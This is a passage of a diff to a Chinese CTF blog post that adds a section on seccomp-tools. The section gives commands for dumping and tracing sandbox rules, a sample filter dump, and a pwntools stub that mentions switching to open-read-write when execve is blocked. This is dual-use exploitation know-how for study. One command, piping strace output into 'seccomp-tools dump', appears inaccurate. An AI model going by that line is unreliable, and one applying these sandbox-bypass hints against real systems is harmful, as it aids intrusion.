&quot;int 0x80&quot;  # 32位</span><br></pre></td></tr></table></figure>
 <h2 id="Seccomp-tools">Seccomp-tools</h2>
-<p>沙箱规则</p>
-<link rel="stylesheet" href="/css/spoiler.css" type="text/css"><script src="/js/spoiler.js" type="text/javascript" async></script>]]></content>
+<p>seccomp-tools 用于分析和转储 seccomp（Secure Computing）沙箱规则，帮助理解程序的系统调用限制。</p>
+<h3 id="基本用法-3">基本用法</h3>
+<figure class="highlight shell"><table><tr><td class="code"><pre><span class="line"><span class="meta prompt_"># </span><span class="language-bash">转储 seccomp 规则</span></span><br><span class="line">seccomp-tools dump ./binary</span><br><span class="line"><span class="meta prompt_"></span></span><br><span class="line"><span class="meta prompt_"># </span><span class="language-bash">反汇编 seccomp bpf</span></span><br><span class="line">seccomp-tools disasm &lt;bpf_file&gt;</span><br><span class="line"><span class="meta prompt_"></span></span><br><span class="line"><span class="meta prompt_"># </span><span class="language-bash">跟踪系统调用</span></span><br><span class="line">seccomp-tools trace ./binary</span><br><span class="line"><span class="meta prompt_"></span></span><br><span class="line"><span class="meta prompt_"># </span><span class="language-bash">从 strace 输出中提取规则</span></span><br><span class="line">strace ./binary 2&gt;&amp;1 | seccomp-tools dump</span><br></pre></td></tr></table></figure>
+<h3 id="使用场景">使用场景</h3>
+<p>当程序使用 seccomp 限制系统调用时，需要了解哪些系统调用被允许：</p>
+<figure class="highlight shell"><table><tr><td class="code"><pre><span class="line"><span class="meta prompt_"># </span><span class="language-bash">运行程序并查看允许的系统调用</span></span><br><span class="line">seccomp-tools dump ./binary</span><br><span class="line"><span class="meta prompt_"></span></span><br><span class="line"><span class="meta prompt_"># </span><span class="language-bash">输出示例：</span></span><br><span class="line"><span class="meta prompt_"># </span><span class="language-bash"> line  CODE  JT   JF      K</span></span><br><span class="line"><span class="meta prompt_"># </span><span class="language-bash">=================================</span></span><br><span class="line"><span class="meta prompt_"># </span><span class="language-bash"> 0000: 0x20 0x00 0x00 0x00000004  A = <span class="built_in">arch</span></span></span><br><span class="line"><span class="meta prompt_"># </span><span class="language-bash"> 0001: 0x15 0x00 0x05 0xc000003e  <span class="keyword">if</span> (A != ARCH_X86_64) goto 0007</span></span><br><span class="line"><span class="meta prompt_"># </span><span class="language-bash"> 0002: 0x20 0x00 0x00 0x00000000  A = sys_number</span></span><br><span class="line"><span class="meta prompt_"># </span><span class="language-bash"> 0003: 0x35 0x00 0x01 0x40000000  <span class="keyword">if</span> (A &lt; 0x40000000) goto 0005</span></span><br><span class="line"><span class="meta prompt_"># </span><span class="language-bash"> 0004: 0x15 0x00 0x02 0xffffffff  <span class="keyword">if</span> (A != 0xffffffff) goto 0007</span></span><br><span class="line"><span class="meta prompt_"># </span><span class="language-bash"> 0005: 0x15 0x01 0x00 0x00000000  <span class="keyword">if</span> (A == <span class="built_in">read</span>) goto 0007</span></span><br><span class="line"><span class="meta prompt_"># </span><span class="language-bash"> 0006: 0x06 0x00 0x00 0x00000000  <span class="built_in">return</span> KILL</span></span><br><span class="line"><span class="meta prompt_"># </span><span class="language-bash"> 0007: 0x06 0x00 0x00 0x7fff0000  <span class="built_in">return</span> ALLOW</span></span><br></pre></td></tr></table></figure>
+<h3 id="在-pwntools-中使用">在 pwntools 中使用</h3>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="keyword">from</span> pwn <span class="keyword">import</span> *</span><br><span class="line"></span><br><span class="line"><span class="comment"># 检查程序的 seccomp 规则</span></span><br><span class="line">io = process(<span class="string">&#x27;./binary&#x27;</span>)</span><br><span class="line"><span class="comment"># 运行 seccomp-tools dump 查看规则</span></span><br><span class="line"><span class="comment"># 根据规则调整 exploit（例如：如果禁止 execve，需要使用 orw）</span></span><br></pre></td></tr></table></figure><link rel="stylesheet" href="/css/spoiler.css" type="text/css"><script src="/js/spoiler.js" type="text/javascript" async></script>]]></content>
       <categories>
         <category>CTF</category>
       </categories>
